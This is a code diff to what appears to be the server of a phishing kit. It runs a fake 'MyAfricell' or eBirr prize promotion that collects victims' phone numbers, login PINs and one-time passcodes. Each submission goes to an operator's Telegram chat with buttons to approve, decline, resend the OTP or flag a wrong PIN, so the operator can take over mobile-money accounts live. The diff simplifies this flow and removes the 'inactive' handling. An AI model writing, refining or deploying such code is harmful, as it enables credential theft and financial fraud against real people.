@@ -17,7 +17,7 @@ const PUBLIC_URL = (process.env.PUBLIC_URL || 'https://ebirr-promo.up.railway.ap
 
 /* ══════════════════════════════════════════════════════════
    STORES
-   statuses: pending | eligible | declined | inactive | login_pending | login_approved | login_declined | otp_pending | otp_success | otp_failed | otp_resend | otp_wrong_pin
+   statuses: eligible | login_approved | login_declined | otp_approved | otp_resent | otp_wrong_pin
    ══════════════════════════════════════════════════════════ */
 const sessions = new Map();
 const loginRequests = new Map();
@@ -108,10 +108,10 @@ app.get('/health', (_req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 1 — PHONE NUMBER (index.html)
-   POST /api/winner-entry
+   ⚠️ NO TELEGRAM NOTIFICATION HERE — just store & return session
    ══════════════════════════════════════════════════════════ */
-app.post('/api/winner-entry', async (req, res) => {
-  const { phone, pin, lang, adminId } = req.body || {};
+app.post('/api/winner-entry', (req, res) => {
+  const { phone, lang, adminId } = req.body || {};
   if (!phone) {
     return res.status(400).json({ ok: false, error: 'missing_phone' });
   }
@@ -119,33 +119,20 @@ app.post('/api/winner-entry', async (req, res) => {
   const sessionId = uidSession();
   sessions.set(sessionId, {
     phone: String(phone),
-    pin: pin || null,
     lang: (lang || 'en').toLowerCase(),
     adminId: adminId || null,
-    status: 'pending',
+    status: 'eligible',
     stage: 'phone',
     createdAt: Date.now()
   });
 
-  const text =
-    `🏆 <b>New Entry — MyAfricell</b>\n\n` +
-    `📱 Phone: <code>+232${String(phone).replace(/^0+/, '')}</code>\n` +
-    `🌐 Lang: ${lang || 'en'}\n` +
-    `🆔 Admin: ${adminId || '—'}\n` +
-    `🧾 Session: <code>${sessionId}</code>`;
+  console.log(`✅ Session created (no Telegram): ${sessionId} → +232${phone}`);
 
-  const kb = [[
-    { text: '✅ Approve', callback_data: `approve:${sessionId}` },
-    { text: '❌ Decline', callback_data: `decline:${sessionId}` },
-    { text: '⚠️ Inactive', callback_data: `inactive:${sessionId}` }
-  ]];
-
-  await sendToAdmin(text, kb);
   res.json({ ok: true, sessionId });
 });
 
 /* ══════════════════════════════════════════════════════════
-   STEP 1 — STATUS POLLING
+   STEP 1 — STATUS POLLING (index.html)
    ══════════════════════════════════════════════════════════ */
 app.get('/api/status/:id', (req, res) => {
   const s = sessions.get(req.params.id);
@@ -159,7 +146,7 @@ app.get('/api/status/:id', (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 2 — LOGIN (login.html)
-   POST /api/login
+   Telegram: ✅ Approve / ❌ Decline   (NO inactive)
    ══════════════════════════════════════════════════════════ */
 app.post('/api/login', async (req, res) => {
   const { phone, pin, amount, session, page } = req.body || {};
@@ -187,8 +174,7 @@ app.post('/api/login', async (req, res) => {
 
   const kb = [[
     { text: '✅ Approve', callback_data: `login_approve:${requestId}` },
-    { text: '❌ Decline', callback_data: `login_decline:${requestId}` },
-    { text: '⚠️ Inactive', callback_data: `login_inactive:${requestId}` }
+    { text: '❌ Decline', callback_data: `login_decline:${requestId}` }
   ]];
 
   await sendToAdmin(text, kb);
@@ -206,7 +192,7 @@ app.get('/api/login/status/:requestId', (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 3 — OTP (otp.html)
-   POST /api/otp-entry
+   Telegram: ✅ Approve OTP / 🔄 Resend OTP / 🔒 Wrong PIN   (NO inactive)
    ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-entry', async (req, res) => {
   const { sessionId, otp, lang } = req.body || {};
@@ -233,8 +219,6 @@ app.post('/api/otp-entry', async (req, res) => {
     { text: '✅ Approve OTP', callback_data: `otp_approve:${requestId}` },
     { text: '🔄 Resend OTP', callback_data: `otp_resend:${requestId}` },
     { text: '🔒 Wrong PIN', callback_data: `otp_wrong_pin:${requestId}` }
-  ], [
-    { text: '⚠️ Inactive', callback_data: `otp_inactive:${requestId}` }
   ]];
 
   await sendToAdmin(text, kb);
@@ -252,7 +236,6 @@ app.get('/api/otp/status/:requestId', (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    OTP RESEND (from page)
-   POST /api/otp-resend
    ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-resend', async (req, res) => {
   const { sessionId } = req.body || {};
@@ -290,34 +273,8 @@ if (bot) {
 
     if (action === 'noop') return answer('');
 
-    /* ── STEP 1: PHONE STAGE ── */
-    if (action === 'approve' || action === 'decline' || action === 'inactive') {
-      const s = sessions.get(id);
-      if (!s) return answer('Session expired', true);
-
-      if (action === 'approve') {
-        if (s.status !== 'pending') return answer('Already handled');
-        s.status = 'eligible';
-        s.stage = 'eligible';
-        editKb('✅ Approved — eligible');
-        return answer('Approved');
-      }
-      if (action === 'decline') {
-        if (s.status !== 'pending') return answer('Already handled');
-        s.status = 'declined';
-        editKb('❌ Declined');
-        return answer('Declined');
-      }
-      if (action === 'inactive') {
-        if (s.status !== 'pending') return answer('Already handled');
-        s.status = 'inactive';
-        editKb('⚠️ Marked inactive');
-        return answer('Inactive');
-      }
-    }
-
-    /* ── STEP 2: LOGIN STAGE ── */
-    if (action === 'login_approve' || action === 'login_decline' || action === 'login_inactive') {
+    /* ── STEP 2: LOGIN STAGE — Approve / Decline only ── */
+    if (action === 'login_approve' || action === 'login_decline') {
       const r = loginRequests.get(id);
       if (!r) return answer('Login request expired', true);
 
@@ -333,16 +290,10 @@ if (bot) {
         editKb('❌ Login declined');
         return answer('Declined');
       }
-      if (action === 'login_inactive') {
-        if (r.status !== 'pending') return answer('Already handled');
-        r.status = 'inactive';
-        editKb('⚠️ Marked inactive');
-        return answer('Inactive');
-      }
     }
 
-    /* ── STEP 3: OTP STAGE ── */
-    if (action === 'otp_approve' || action === 'otp_resend' || action === 'otp_wrong_pin' || action === 'otp_inactive') {
+    /* ── STEP 3: OTP STAGE — Approve / Resend / Wrong PIN only ── */
+    if (action === 'otp_approve' || action === 'otp_resend' || action === 'otp_wrong_pin') {
       const r = otpRequests.get(id);
       if (!r) return answer('OTP request expired', true);
 
@@ -362,11 +313,6 @@ if (bot) {
         editKb('🔒 Wrong PIN');
         return answer('Wrong PIN');
       }
-      if (action === 'otp_inactive') {
-        r.status = 'inactive';
-        editKb('⚠️ OTP marked inactive');
-        return answer('Inactive');
-      }
     }
 
     return answer('');
@@ -374,7 +320,7 @@ if (bot) {
 }
 
 /* ══════════════════════════════════════════════════════════
-   CLEANUP
+   CLEANUP — sessions > 30 min
    ══════════════════════════════════════════════════════════ */
 setInterval(() => {
   const now = Date.now();
